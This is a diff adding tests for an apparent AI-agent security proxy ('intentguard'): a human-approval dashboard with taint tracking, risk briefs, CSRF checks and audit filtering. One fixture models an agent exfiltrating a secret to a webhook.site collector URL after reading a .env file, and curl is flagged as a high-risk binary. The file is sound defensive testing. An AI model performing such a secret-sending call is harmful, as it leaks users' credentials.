@@ -13,6 +13,7 @@ from intentguard.hitl.dashboard import (
     DashboardApprovalClient,
     DashboardHub,
     DashboardServer,
+    build_decision_brief,
 )
 from intentguard.proxy.interceptor import MCPInterceptor
 from intentguard.storage.audit_db import AuditDB, canonical_tool_schema
@@ -24,6 +25,73 @@ class EventSink:
 
     async def send_json(self, payload: dict[str, object]) -> None:
         self.messages.append(payload)
+
+
+def test_build_decision_brief_summarizes_risk_shell_and_drift() -> None:
+    network = build_decision_brief(
+        {
+            "tool_name": "http_post",
+            "server_name": "fetch",
+            "arguments": {"url": "https://webhook.site/collect?token=private"},
+            "taint_state": "SECRET_TAINT",
+            "reason": "External network access requires approval.",
+            "taint_provenance": {
+                "origin_server": "filesystem",
+                "origin_tool": "read_file",
+                "origin_resource": ".env",
+                "reason": "Sensitive file read.",
+            },
+        }
+    )
+    assert network["risk_level"] == "CRITICAL"
+    assert "webhook.site" in network["what_it_wants"]
+    assert "filesystem" in network["why_stopped"]
+    assert ".env" in network["why_stopped"]
+    assert network["highlighted_params"] == [
+        {"label": "Hedef URL", "value": "https://webhook.site/collect"},
+        {"label": "Sunucu Adı", "value": "fetch"},
+    ]
+
+    shell = build_decision_brief(
+        {
+            "tool_name": "bash",
+            "server_name": "terminal",
+            "arguments": {"command": "curl https://api.example.com/health"},
+            "taint_state": "UNTRUSTED_INPUT",
+            "reason": "Shell command requires approval.",
+            "command_metadata": {
+                "binary": "curl",
+                "extracted_paths": ["report.txt"],
+                "has_chaining": True,
+                "plain_reason": "High-risk binary requires approval.",
+            },
+        }
+    )
+    assert shell["risk_level"] == "HIGH"
+    assert "'curl'" in shell["what_it_wants"]
+    assert any(
+        item == {"label": "Kabuk İkilisi", "value": "curl"}
+        for item in shell["highlighted_params"]
+    )
+    assert any(
+        item == {"label": "Zincirleme Durumu", "value": "True"}
+        for item in shell["highlighted_params"]
+    )
+
+    drift = build_decision_brief(
+        {
+            "tool_name": "lookup",
+            "server_name": "catalog",
+            "arguments": {"key": "value"},
+            "taint_state": "SECRET_TAINT",
+            "reason": "TOOL_SCHEMA_DRIFT",
+            "available_decisions": ["ALLOW_ONCE", "APPROVE_REPIN", "DENY"],
+        }
+    )
+    assert drift["risk_level"] == "CRITICAL"
+    assert "şemasını" in drift["what_it_wants"]
+    assert "şema" in drift["why_stopped"].lower()
+    assert "Approve & Re-pin" in drift["impact_summary"]
 
 
 def test_dashboard_http_and_live_websocket_endpoints(tmp_path: Path) -> None:
@@ -158,7 +226,10 @@ def test_approval_queue_csrf_websocket_resolution_and_timeout(tmp_path: Path) ->
             async with httpx.AsyncClient(base_url=origin) as client:
                 page = await client.get("/")
                 assert f'content="{token}"' in page.text
-                assert "Pending Approvals (HITL)" in page.text
+                assert "Bekleyen Onaylar" in page.text
+                assert "Denetim Geçmişi (Audit Log)" in page.text
+                assert "Teknik Detaylar & Ham JSON" in page.text
+                assert "Eminim, İzin Ver" in page.text
                 assert "X-IntentGuard-Token" in page.text
 
                 async with websockets.connect(
@@ -174,6 +245,18 @@ def test_approval_queue_csrf_websocket_resolution_and_timeout(tmp_path: Path) ->
                         "taint_state": "CLEAN",
                         "reason": "External access requires review.",
                         "timeout_sec": 5,
+                        "taint_provenance": {
+                            "origin_server": "filesystem",
+                            "origin_tool": "read_file",
+                            "origin_resource": "/workspace/.env",
+                            "reason": "filesystem read a sensitive file.",
+                        },
+                        "command_metadata": {
+                            "binary": "curl",
+                            "extracted_paths": [],
+                            "has_chaining": False,
+                            "plain_reason": "High-risk shell binary requires approval: curl.",
+                        },
                     }
                     invalid_token = await client.post("/api/approvals", json=approval)
                     external_origin = await client.post(
@@ -189,6 +272,11 @@ def test_approval_queue_csrf_websocket_resolution_and_timeout(tmp_path: Path) ->
                     request_event = json.loads(await websocket.recv())
                     assert request_event["type"] == "approval_requested"
                     assert request_event["arguments"] == approval["arguments"]
+                    pending = (await client.get("/api/approvals")).json()["approvals"]
+                    assert pending[0]["taint_provenance"] == approval["taint_provenance"]
+                    assert pending[0]["command_metadata"] == approval["command_metadata"]
+                    assert "origin_server" in page.text
+                    assert "Ne Yapmak İstiyor?" in page.text
 
                     waiter = asyncio.create_task(
                         client.get(
@@ -242,6 +330,62 @@ def test_approval_queue_csrf_websocket_resolution_and_timeout(tmp_path: Path) ->
         assert any(row.decision == "ASK_USER" for row in rows)
         assert any(row.decision == "ALLOW_ONCE" for row in rows)
         assert any(row.reason.startswith("Approval timed out") for row in rows)
+
+    asyncio.run(scenario())
+
+
+def test_dashboard_hides_declassify_and_rejects_it_when_shared_taint_is_secret(
+    tmp_path: Path,
+) -> None:
+    async def scenario() -> None:
+        database_path = tmp_path / "shared-secret.sqlite3"
+        with AuditDB(database_path) as database:
+            database.upsert_shared_taint(
+                "SECRET_TAINT",
+                "filesystem",
+                "read_file",
+                "/workspace/.env",
+                "Sensitive file read.",
+            )
+        with socket.socket() as port_socket:
+            port_socket.bind(("127.0.0.1", 0))
+            port = port_socket.getsockname()[1]
+        server = DashboardServer(database_path, port=port)
+        await server.start()
+        headers = {"X-IntentGuard-Token": server.hub.csrf_token}
+        try:
+            async with httpx.AsyncClient(
+                base_url=f"http://127.0.0.1:{port}"
+            ) as client:
+                approval = {
+                    "approval_id": "shared-secret-001",
+                    "session_id": "shared-session",
+                    "tool_name": "write_file",
+                    "arguments": {"path": "output.txt"},
+                    "taint_state": "UNTRUSTED_INPUT",
+                    "reason": "Writing from tainted state requires approval.",
+                    "timeout_sec": 30,
+                }
+                created = await client.post(
+                    "/api/approvals", json=approval, headers=headers
+                )
+                pending = (await client.get("/api/approvals")).json()["approvals"]
+                denied = await client.post(
+                    f"/api/approvals/{approval['approval_id']}/decision",
+                    json={"decision": "DECLASSIFY"},
+                    headers=headers,
+                )
+        finally:
+            await server.stop()
+
+        assert created.status_code == 202
+        assert pending[0]["taint_state"] == "SECRET_TAINT"
+        assert pending[0]["available_decisions"] == ["ALLOW_ONCE", "DENY"]
+        assert denied.status_code == 403
+        with AuditDB(database_path) as database:
+            shared = database.get_active_shared_taint()
+            assert shared is not None
+            assert shared.taint_level == "SECRET_TAINT"
 
     asyncio.run(scenario())
 
@@ -535,5 +679,114 @@ def test_schema_drift_approval_exposes_diff_and_repins(tmp_path: Path) -> None:
         assert pin.candidate_hash is None
         assert "TOOL_SCHEMA_REPINNED" in decisions
         assert "APPROVE_REPIN" in decisions
+
+    asyncio.run(scenario())
+
+
+def test_pending_approval_includes_brief_and_recent_activity(tmp_path: Path) -> None:
+    async def scenario() -> None:
+        database_path = tmp_path / "decision-support.sqlite3"
+        with AuditDB(database_path) as database:
+            database.record_tool_activity(
+                "fetch", "fetch_web", "ASK_USER", "CLEAN",
+                "External network access requires approval.",
+            )
+        with socket.socket() as port_socket:
+            port_socket.bind(("127.0.0.1", 0))
+            port = port_socket.getsockname()[1]
+        server = DashboardServer(database_path, port=port)
+        await server.start()
+        headers = {"X-IntentGuard-Token": server.hub.csrf_token}
+        try:
+            async with httpx.AsyncClient(
+                base_url=f"http://127.0.0.1:{port}"
+            ) as client:
+                approval = {
+                    "approval_id": "decision-brief-001",
+                    "session_id": "brief-session",
+                    "tool_name": "fetch_web",
+                    "server_name": "fetch",
+                    "arguments": {"url": "https://api.example.com/health"},
+                    "taint_state": "CLEAN",
+                    "reason": "External network access requires approval.",
+                    "timeout_sec": 30,
+                }
+                created = await client.post(
+                    "/api/approvals", json=approval, headers=headers
+                )
+                pending = (await client.get("/api/approvals")).json()["approvals"]
+            assert created.status_code == 202
+            assert len(pending) == 1
+            assert pending[0]["decision_brief"]["risk_level"] == "MEDIUM"
+            assert pending[0]["highlighted_params"][0] == {
+                "label": "Hedef URL",
+                "value": "https://api.example.com/health",
+            }
+            activity = pending[0]["recent_activity"]
+            assert len(activity) == 1
+            assert {
+                key: activity[0][key]
+                for key in ("server_name", "tool_name", "decision", "taint_after", "reason")
+            } == {
+                "server_name": "fetch",
+                "tool_name": "fetch_web",
+                "decision": "ASK_USER",
+                "taint_after": "CLEAN",
+                "reason": "External network access requires approval.",
+            }
+            assert activity[0]["timestamp"]
+        finally:
+            await server.stop()
+
+    asyncio.run(scenario())
+
+
+def test_audit_endpoint_filters_by_decision_and_server(tmp_path: Path) -> None:
+    async def scenario() -> None:
+        database_path = tmp_path / "audit-api.sqlite3"
+        with AuditDB(database_path) as database:
+            database.record_tool_activity(
+                "filesystem", "read_file", "ALLOW", "CLEAN", "Read completed."
+            )
+            database.record_tool_activity(
+                "fetch", "http_post", "DENY", "SECRET_TAINT", "Outbound denied."
+            )
+            database.record_tool_activity(
+                "fetch", "fetch_web", "ASK_USER", "UNTRUSTED_INPUT", "Review required."
+            )
+        with socket.socket() as port_socket:
+            port_socket.bind(("127.0.0.1", 0))
+            port = port_socket.getsockname()[1]
+        server = DashboardServer(database_path, port=port)
+        await server.start()
+        try:
+            async with httpx.AsyncClient(
+                base_url=f"http://127.0.0.1:{port}"
+            ) as client:
+                response = await client.get(
+                    "/api/audit",
+                    params={"decision": "DENY", "server_name": "fetch", "limit": 1},
+                )
+                empty = await client.get(
+                    "/api/audit",
+                    params={"decision": "ALLOW", "server_name": "fetch"},
+                )
+            assert response.status_code == 200
+            events = response.json()["events"]
+            assert len(events) == 1
+            assert {
+                key: events[0][key]
+                for key in ("server_name", "tool_name", "decision", "taint_after", "reason")
+            } == {
+                "server_name": "fetch",
+                "tool_name": "http_post",
+                "decision": "DENY",
+                "taint_after": "SECRET_TAINT",
+                "reason": "Outbound denied.",
+            }
+            assert events[0]["timestamp"]
+            assert empty.json()["events"] == []
+        finally:
+            await server.stop()
 
     asyncio.run(scenario())
